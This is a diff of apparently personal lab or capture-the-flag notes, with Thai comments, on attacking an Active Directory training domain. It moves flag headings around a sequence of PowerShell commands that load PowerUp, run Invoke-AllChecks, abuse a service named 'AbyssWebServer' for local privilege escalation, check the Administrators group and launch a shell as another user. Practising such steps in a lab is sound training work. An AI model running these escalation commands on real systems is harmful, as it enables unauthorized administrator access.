@@ -37,14 +37,7 @@ Get-DomainTrust -Domain dollarcorp.moneycorp.local
 ```powershell
 . .\PowerUp.ps1
 
-Invoke-AllChecks
-```
-
----
-### Flag 6
-
-```powershell
-. C:\AD\Tools\PowerUp.ps1    #ได้ flag แล้ว                            
+Invoke-AllChecks #ได้ flag แล้ว
 ```
 
 ```powershell
@@ -52,8 +45,17 @@ Invoke-ServiceAbuse -Name 'AbyssWebServer'
 ```
 
 ```powershell
+net localgroup Administrators #เช็คดู
+```
+
+```powershell
 runas /user:john cmd.exe 
 ```
+
+
+---
+### Flag 6
+
 
 ---
 ### Flag 7
